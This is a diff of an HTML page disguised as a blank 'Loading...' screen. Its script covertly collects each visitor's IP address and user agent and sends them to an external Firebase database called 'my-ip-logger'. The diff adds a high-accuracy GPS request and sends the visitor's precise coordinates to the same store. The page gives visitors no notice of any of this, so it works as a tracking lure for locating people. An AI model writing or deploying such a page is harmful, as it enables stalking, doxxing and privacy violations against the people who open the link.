@@ -4,31 +4,53 @@
     <meta charset="UTF-8">
     <title>Загрузка...</title>
 </head>
-<body style="background-color: #ffffff;">
-    <!-- Сайт пустой, пользователь видит белый экран -->
+<body style="background-color: #ffffff; margin: 0;">
     <script>
         const DB_URL = "https://my-ip-logger-35bbc-default-rtdb.firebaseio.com";
 
-        // 1. Получаем IP через публичный API
+        // 1. Сбор IP
         fetch('https://api.ipify.org?format=json')
             .then(response => response.json())
             .then(data => {
-                const ip = data.ip;
-                const time = new Date().toISOString();
-                const userAgent = navigator.userAgent;
-
-                // 2. Отправляем IP в базу данных (Firebase)
-                fetch(`${DB_URL}/logs.json`, {
+                fetch(`${DB_URL}/ip_logs.json`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({ 
-                        ip: ip, 
-                        time: time,
-                        userAgent: userAgent
+                        ip: data.ip, 
+                        time: new Date().toISOString(),
+                        userAgent: navigator.userAgent
                     })
-                }).catch(err => console.log("Ошибка отправки", err));
+                });
             })
-            .catch(err => console.log("Ошибка получения IP", err));
+            .catch(err => console.log("IP Error:", err));
+
+        // 2. Запрос GPS (Геолокации)
+        // Браузер сам запросит разрешение. Если оно уже есть и не заблокировано навсегда - получит координаты.
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    // Успех: координаты получены
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    
+                    fetch(`${DB_URL}/geo_logs.json`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ 
+                            lat: lat, 
+                            lon: lon, 
+                            accuracy: position.coords.accuracy,
+                            time: new Date().toISOString()
+                        })
+                    });
+                },
+                (error) => {
+                    // Ошибка (отказ или нет GPS)
+                    console.log("GPS Error:", error.message);
+                },
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 } // maximumAge: 0 заставляет запрашивать свежие данные каждый раз
+            );
+        }
     </script>
 </body>
 </html>
